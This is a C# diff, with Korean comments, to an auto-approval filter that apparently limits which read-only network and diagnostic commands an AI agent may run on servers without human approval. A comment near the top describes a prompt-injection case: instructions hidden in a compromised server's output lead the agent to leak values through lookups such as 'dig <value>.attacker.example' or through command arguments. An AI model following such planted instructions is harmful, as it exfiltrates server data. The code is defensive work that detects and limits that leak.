@@ -13,7 +13,7 @@ public static partial class ReadOnlyCommands
     // 명령의 인자도 밖으로 나가는 데이터다. 침해된 서버의 출력에 심은 지시에 속은 Claude 가 다른 서버에서 읽은 값을
     //   ① dig <값>.공격자.example 처럼 조회할 이름에 싣거나  ② grep <값> /var/log/syslog 처럼 공격자 서버로 가는 명령 글자에 실으면
     // "서버를 바꾸지 않는 조회" 라도 유출이 된다. ①은 대상을 정해진 것으로 제한해 막고, ②는 길이와 모양으로 한 번에 실을 수 있는 양을 줄인다
-    // (사람이 읽는 짧은 낱말까지 가려낼 수는 없다 — 남는 한계는 docs/guide 에 적었다).
+    // (완전히 막지는 못한다: 짧은 낱말 · 공인 IPv4 숫자 · 여러 번 나눠 보내기 — 남는 한계는 docs/guide 에 적었다).
 
     // ================================================================ 이름 조회 · 접속 대상
 
@@ -24,15 +24,24 @@ public static partial class ReadOnlyCommands
     private static readonly Regex Ipv6CharsRx = new(@"^[0-9A-Fa-f:.]+\z", ReadOpts);
 
     private static HashSet<string>? KnownHostSet(IEnumerable<string>? hosts) =>
-        hosts?.Select(h => h.Trim()).Where(h => h.Length > 0 && (HostNameRx.IsMatch(h) || IsIpLiteral(h))).ToHashSet(StringComparer.OrdinalIgnoreCase);
+        hosts?.Select(h => h.Trim()).Where(h => h.Length > 0 && (HostNameRx.IsMatch(h) || IsIpLiteral(h))).Select(CanonicalHost).ToHashSet(StringComparer.OrdinalIgnoreCase);
+
+    /// <summary>IPv6 는 같은 주소를 여러 모양으로 쓸 수 있다 (2001:DB8:0::7 = 2001:db8::7) → 한 모양으로</summary>
+    private static string CanonicalHost(string x) => x.Contains(':') && IsIpLiteral(x) ? IPAddress.Parse(x).ToString() : x;
+
+    private static bool IsKnownHost(string x) => _knownHosts?.Contains(CanonicalHost(x)) == true;
 
     /// <summary>IP 리터럴 (점 네 자리 IPv4 · 영역 지정 없는 IPv6). 1 · 0x7f.1 처럼 줄여 쓴 IPv4 는 아니다</summary>
     private static bool IsIpLiteral(string x) =>
         Ipv4Rx.IsMatch(x) || (x.Contains(':') && Ipv6CharsRx.IsMatch(x) && IPAddress.TryParse(x, out var ip) && ip.AddressFamily == AddressFamily.InterNetworkV6);
 
-    /// <summary>이름을 풀거나 패킷을 보내도 되는 대상: IP 리터럴 · localhost · 등록된 호스트의 주소와 정확히 같은 것. 임의 도메인 이름은 승인 창으로</summary>
+    /// <summary>
+    /// 이름을 풀거나 패킷을 보내도 되는 대상: IPv4 리터럴 · ::1 · localhost · 등록된 호스트의 주소와 같은 것. 임의 도메인 이름은 승인 창으로.
+    /// 그 밖의 IPv6 도 승인 창으로 — 주소 뒤쪽 64비트는 받는 쪽이 마음대로 정할 수 있어 값을 싣는 자리가 되고(역방향 조회 dig -x 는 그 대역의 DNS 서버로 간다),
+    /// IPv6 연결이 없는 서버에서도 질의는 나간다
+    /// </summary>
     private static bool NetTargetOk(string x) =>
-        IsIpLiteral(x) || x.Equals("localhost", StringComparison.OrdinalIgnoreCase) || _knownHosts?.Contains(x) == true;
+        Ipv4Rx.IsMatch(x) || x.Equals("localhost", StringComparison.OrdinalIgnoreCase) || CanonicalHost(x) == "::1" || IsKnownHost(x);
 
     private static readonly HashSet<string> DnsTypes = new(StringComparer.OrdinalIgnoreCase)
     {
@@ -45,27 +54,29 @@ public static partial class ReadOnlyCommands
         @"^\+(?:(?:no)?(?:short|all|answer|authority|additional|question|comments|stats|cmd|trace|tcp|vc|recurse|rec|ttlid|ttlunits|identify|multiline|dnssec|edns|nssearch|qr|crypto|search)" +
         @"|(?:time|timeout|tries|retry|bufsize)=[0-9]{1,4})\z", ReadOpts);
 
-    /// <summary>dig: 조회 대상은 NetTargetOk 만. @서버 · -f(파일) · -k/-y(TSIG 키) 등 모르는 옵션은 거부</summary>
+    /// <summary>dig: 조회 대상은 NetTargetOk 이고 하나만 (dig 는 이름 · -x · -q 를 여러 번 받는다). @서버 · -f(파일) · -k/-y(TSIG 키) 등 모르는 옵션은 거부</summary>
     private static bool ShDigOk(List<string> a)
     {
+        var targets = 0;
         for (var i = 0; i < a.Count; i++)
         {
             var x = a[i];
             if (x[0] == '+') { if (!DigPlusRx.IsMatch(x)) return false; continue; }
-            if (x[0] != '-') { if (!DnsTypes.Contains(x) && !NetTargetOk(x)) return false; continue; }
+            if (x[0] != '-') { if (DnsTypes.Contains(x)) continue; if (!NetTargetOk(x)) return false; targets++; continue; }
             if (x is "-4" or "-6" or "-r" or "-u" or "-v" or "-h") continue;
             if (x.Length < 2 || "xqtcpb".IndexOf(x[1]) < 0) return false;
             var val = x.Length > 2 ? x[2..] : At(a, ++i);
             var ok = x[1] switch
             {
-                'x' or 'b' => IsIpLiteral(val),
+                'x' or 'b' => IsIpLiteral(val) && NetTargetOk(val),
                 'q' => NetTargetOk(val),
                 'p' => PositiveAtMost(val, 65535),
                 _ => DnsTypes.Contains(val),   // -t · -c
             };
             if (!ok) return false;
+            if (x[1] is 'x' or 'q') targets++;
         }
-        return true;
+        return targets <= 1;
     }
 
     /// <summary>getent: 비밀번호 해시 표는 거부, hosts · ahosts* · networks 는 이름을 DNS 로 푼다 → 대상은 NetTargetOk 만</summary>
@@ -105,7 +116,7 @@ public static partial class ReadOnlyCommands
             .Where(w => w.Contains('.') && w.Any(char.IsAsciiLetter)).All(SocketHostOk);
     }
 
-    /// <summary>주소[:포트] · [IPv6]:포트 · 주소/길이 에서 주소 부분이 NetTargetOk (비었거나 * 면 조건 없음)</summary>
+    /// <summary>주소[:포트] · [IPv6]:포트 · 주소/길이 에서 주소 부분이 IP 이거나 NetTargetOk (비었거나 * 면 조건 없음). 이 서버의 소켓을 고르는 필터라 IP 는 밖으로 나가지 않는다 → IPv6 도 허용</summary>
     private static bool SocketHostOk(string s)
     {
         var h = s;
@@ -120,7 +131,7 @@ public static partial class ReadOnlyCommands
             var cut = h.IndexOfAny(new[] { ':', '/' });
             if (cut >= 0) h = h[..cut];
         }
-        return h.Length == 0 || h == "*" || NetTargetOk(h);
+        return h.Length == 0 || h == "*" || IsIpLiteral(h) || NetTargetOk(h);
     }
 
     private static readonly HashSet<string> PsDnsSwitches = new(StringComparer.Ordinal)
@@ -153,7 +164,7 @@ public static partial class ReadOnlyCommands
             while (true)
             {
                 if (name == "name" ? !NetTargetOk(val) : !DnsTypes.Contains(val))
-                { reason = $"조회 대상은 IP · localhost · 등록된 호스트 주소만 (임의 이름은 DNS 로 값이 나갈 수 있음): {val}"; return false; }
+                { reason = $"조회 대상은 IPv4 · localhost · 등록된 호스트 주소만 (임의 이름 · IPv6 주소는 DNS 로 값이 나갈 수 있음): {val}"; return false; }
                 if (k + 2 >= args.Count || args[k + 1].Kind != PsKind.Comma) break;
                 k += 2;
                 val = args[k].Text;
@@ -162,33 +173,68 @@ public static partial class ReadOnlyCommands
         return true;
     }
 
-    // ================================================================ 길고 뜻 없는 문자열 (인코딩한 값)
+    // ================================================================ 인자로 나가는 글자의 양 · 뜻 없는 문자열 (인코딩한 값)
 
     /// <summary>자동 승인하는 명령의 길이 상한. 점검 명령 여럿을 이어도 보통 이 안이다</summary>
-    internal const int MaxAutoApproveLength = 300;
-
-    private const int MaxWordLength = 128;
+    internal const int MaxAutoApproveLength = 200;
 
     /// <summary>
-    /// 공백으로 나눈 낱말 하나가 너무 길거나 인코딩한 값(base64 · 16진수 · 액세스 키)처럼 보인다. 로그 경로 · 파드 이름 · 이벤트 로그 이름처럼
-    /// 구분자로 나뉘고 읽을 수 있는 낱말은 걸리지 않게 조각 단위로 본다. IP 리터럴 · 등록된 호스트 주소는 제외
+    /// 인자의 영숫자(옵션 이름 포함, 허용 목록의 명령 · cmdlet · WMI 클래스 이름과 등록된 호스트 주소 제외) 합의 상한.
+    /// 모양 검사는 인코딩을 바꾸거나 잘게 끊으면 지나가므로, 어떻게 끊어도 한 명령에 실리는 양이 이 안이 되게 한다. 흔한 점검 명령은 85자를 넘지 않는다
     /// </summary>
-    private static bool HasOpaqueWord(string command, CommandShell shell, out string word)
+    internal const int MaxArgumentText = 100;
+
+    /// <summary>PowerShell 은 속성 · 채널 이름이 길다 (Select-Object Caption,Version,BuildNumber,LastBootUpTime,FreePhysicalMemory …)</summary>
+    internal const int MaxArgumentTextPs = 140;
+
+    private const int MaxWordLength = 80;   // 가장 긴 이벤트 로그 이름(71자)이 들어간다. 쉼표 목록은 항목마다
+    private const int MaxRunLength = 24;    // 구분자 없이 이어진 영숫자
+    private const int MaxCamelRunLength = 40;
+
+    /// <summary>대문자로 낱말이 나뉘는 이름 (AntivirusSignatureLastUpdated · NumberOfLogicalProcessors) — 속성 · 채널 이름은 24자를 넘기도 한다</summary>
+    private static readonly Regex CamelRunRx = new(@"^(?:[A-Z]{1,4}[a-z]+){2,}\z", ReadOpts);
+
+    /// <summary>사용자:비밀번호@ 가 든 주소 (postgres://admin:pw@10.0.3.7/prod)</summary>
+    private static readonly Regex UrlCredentialRx = new(@"://[^/@\s:]*:[^/@\s]+@", ReadOpts);
+
+    /// <summary>허용 목록에 있는 이름 그대로인 낱말 — 데이터가 아니다</summary>
+    private static bool IsVocabulary(string w, CommandShell shell) => shell switch
     {
+        CommandShell.Sh => w == "sudo" || ShSimple.Contains(w) || ShSubcommands.Contains(w),
+        CommandShell.PowerShell => PsResolve(w) != null || WinNative.Contains(w) || PsWmiClasses.Contains(w),
+        _ => WinNative.Contains(w) || CmdBuiltins.Contains(w),
+    };
+
+    /// <summary>
+    /// 공백으로 나눈 낱말 하나가 너무 길거나 인코딩한 값(base64 · 16진수 · 액세스 키 · IPv6 주소에 실은 값)처럼 보인다, 또는 인자 글자가 모두 합쳐 너무 많다.
+    /// 로그 경로 · 파드 이름 · 이벤트 로그 이름처럼 구분자로 나뉘고 읽을 수 있는 낱말은 걸리지 않게 조각 단위로 본다. 등록된 호스트 주소는 제외
+    /// </summary>
+    private static bool CarriesData(string command, CommandShell shell, out string reason)
+    {
+        reason = "";
+        var total = 0;
         foreach (var (text, _) in TokensWithQuote(command, shell == CommandShell.Cmd ? DoubleQuoteOnly : BothQuotes))
-            foreach (var w in text.Split(new[] { ' ', '\t' }, StringSplitOptions.RemoveEmptyEntries))
-                if (IsOpaqueWord(w)) { word = w; return true; }
-        word = "";
-        return false;
+            foreach (var part in text.Split(new[] { ' ', '\t' }, StringSplitOptions.RemoveEmptyEntries))
+            {
+                var w = part.Trim(';', '|', '&');
+                if (IsVocabulary(w, shell) || IsKnownHost(w)) continue;
+                if (IsOpaqueWord(w)) { reason = $"길거나 인코딩한 값처럼 보이는 낱말: {w}"; return true; }
+                total += w.Count(char.IsAsciiLetterOrDigit);
+            }
+        var max = shell == CommandShell.PowerShell ? MaxArgumentTextPs : MaxArgumentText;
+        if (total <= max) return false;
+        reason = $"인자 글자가 너무 많음 (영숫자 {total}자, 자동 승인은 {max}자까지)";
+        return true;
     }
 
     private static bool IsOpaqueWord(string w)
     {
-        if (w.Length > MaxWordLength) return true;
-        if (w.Length < 20 || IsIpLiteral(w) || _knownHosts?.Contains(w) == true) return false;
+        if ((w.Length > MaxWordLength && w.Split(',').Any(x => x.Length > MaxWordLength)) || UrlCredentialRx.IsMatch(w)) return true;
+        if (w.Length < 20) return false;
         int alnum = 0, digits = 0, alnumFlips = 0;       // 영숫자만 이어진 조각
         int b64 = 0, b64Flips = 0;                       // 영숫자 + / = 로 이어진 조각
-        int hex = 0;                                     // 16진 숫자와 - : 로 이어진 조각 (UUID · 지문)
+        bool upper = false, lower = false, digit = false; //   그 안에 대문자 · 소문자 · 숫자가 있나
+        int hex = 0, colons = 0;                         // 16진 숫자와 - : 로 이어진 조각 (UUID · 지문 · IPv6 주소)
         var flips = 0;                                   // 낱말 전체의 글자 ↔ 숫자 바뀜
         for (var i = 0; i < w.Length; i++)
         {
@@ -198,10 +244,19 @@ public static partial class ReadOnlyCommands
             if (flip) { flips++; alnumFlips++; b64Flips++; }
             if (isAlnum) { alnum++; if (char.IsAsciiDigit(c)) digits++; }
             else { alnum = 0; digits = 0; alnumFlips = 0; }
-            if (isAlnum || c is '+' or '/' or '=') b64++; else { b64 = 0; b64Flips = 0; }
-            if (char.IsAsciiHexDigit(c)) hex++; else if (c is not ('-' or ':')) hex = 0;
-            if (alnum >= 40 || (alnum >= 20 && (alnumFlips >= 2 || digits == alnum)) || (b64 >= 32 && b64Flips >= 6) || hex >= 32 || flips >= 16) return true;
+            if (isAlnum || c is '+' or '/' or '=')
+            {
+                b64++;
+                upper |= char.IsAsciiLetterUpper(c); lower |= char.IsAsciiLetterLower(c); digit |= char.IsAsciiDigit(c);
+            }
+            else { b64 = 0; b64Flips = 0; upper = lower = digit = false; }
+            if (char.IsAsciiHexDigit(c)) hex++; else if (c == ':') colons++; else if (c != '-') hex = colons = 0;
+            if (alnum >= 20 && (alnumFlips >= 2 || digits == alnum)) return true;
+            if (b64 >= 32 && (b64Flips >= 6 || (upper && lower && digit && w[0] != '/'))) return true;   // / 로 시작하면 경로 (/opt/App1/logs/…)
+            if (hex >= 32 || (hex >= 20 && colons >= 3) || flips >= 16) return true;
         }
-        return false;
+        return AlnumRunRx.Matches(w).Any(m => m.Length >= MaxCamelRunLength || (m.Length >= MaxRunLength && !CamelRunRx.IsMatch(m.Value)));
     }
+
+    private static readonly Regex AlnumRunRx = new("[A-Za-z0-9]+", ReadOpts);
 }
